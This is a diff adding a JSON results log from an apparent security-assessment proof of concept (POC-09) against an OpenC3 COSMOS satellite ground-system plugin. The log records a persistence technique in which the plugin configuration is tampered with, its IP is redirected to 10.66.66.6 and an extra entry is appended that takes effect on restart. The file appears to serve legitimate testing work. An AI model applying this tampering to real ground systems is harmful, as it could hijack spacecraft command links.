@@ -1,0 +1,48 @@
+{
+  "poc_id": "POC-09",
+  "finding_id": "C-08",
+  "name": "openc3-operator volume persistence",
+  "mitre": [
+    "T1574.002",
+    "T1543",
+    "T1546"
+  ],
+  "sparta": [
+    "PER-0002.06",
+    "IMP-0003"
+  ],
+  "started": "2026-04-22T18:36:04.718964",
+  "plugin_dir": "/Users/hostlocal/OrbStack/ubuntu/home/hostlocal/satellite/cosmos-project/plugins/DEFAULT/openc3-cosmos-cfs",
+  "mode": "attack",
+  "steps": [],
+  "primitive2_original_sha256": "44e50f8fdfc286019e330b4beb9c0afbf352438d1195ce6cea00c62788496657",
+  "primitive2_tampered_sha256": "32d497345f49bb5f222a8255f91faeeb876368afa7ed1b9c55aa44bb9c593640",
+  "primitive2": {
+    "path": "/Users/hostlocal/OrbStack/ubuntu/home/hostlocal/satellite/cosmos-project/plugins/DEFAULT/openc3-cosmos-cfs/plugin_instance.json",
+    "new_ip": "10.66.66.6",
+    "backup": "/Users/hostlocal/OrbStack/ubuntu/home/hostlocal/satellite/cosmos-project/plugins/DEFAULT/openc3-cosmos-cfs/plugin_instance.json.poc09.bak"
+  },
+  "primitive3_path": "/Users/hostlocal/OrbStack/ubuntu/home/hostlocal/satellite/cosmos-project/plugins/DEFAULT/openc3-cosmos-cfs/plugin_instance.json",
+  "success": true,
+  "primitives_deployed": [
+    2,
+    3
+  ],
+  "log": [
+    "[2026-04-22 18:36:04.718] ================================================================",
+    "[2026-04-22 18:36:04.719] POC-09 (C-08) — volume persistence via ./plugins/DEFAULT/",
+    "[2026-04-22 18:36:04.719] Target plugin dir: /Users/hostlocal/OrbStack/ubuntu/home/hostlocal/satellite/cosmos-project/plugins/DEFAULT/openc3-cosmos-cfs",
+    "[2026-04-22 18:36:04.719] ================================================================",
+    "[2026-04-22 18:36:04.720] [!] no writable targets/*/lib under /Users/hostlocal/OrbStack/ubuntu/home/hostlocal/satellite/cosmos-project/plugins/DEFAULT/openc3-cosmos-cfs",
+    "[2026-04-22 18:36:04.721] [*] Primitive 2 — current plugin_instance.json sha256 = 44e50f8fdfc286019e330b4beb9c0afbf352438d1195ce6cea00c62788496657",
+    "[2026-04-22 18:36:04.723] [+] backup saved -> /Users/hostlocal/OrbStack/ubuntu/home/hostlocal/satellite/cosmos-project/plugins/DEFAULT/openc3-cosmos-cfs/plugin_instance.json.poc09.bak",
+    "[2026-04-22 18:36:04.724] [+] variables.ip: '127.0.0.1' -> '10.66.66.6'",
+    "[2026-04-22 18:36:04.728] [+] tampered sha256 = 32d497345f49bb5f222a8255f91faeeb876368afa7ed1b9c55aa44bb9c593640",
+    "[2026-04-22 18:36:04.731] [+] Primitive 3 — appended POC09_MSVC to plugin_txt_lines",
+    "[2026-04-22 18:36:04.731] \n[*] Next openc3.sh restart (or init container run) will activate the persistence.",
+    "[2026-04-22 18:36:04.731] [*] Verify:  cat /tmp/poc09_persistence_beacon.json",
+    "[2026-04-22 18:36:04.731] \n================================================================",
+    "[2026-04-22 18:36:04.731] [RESULT] success=True",
+    "[2026-04-22 18:36:04.731] ================================================================"
+  ]
+}
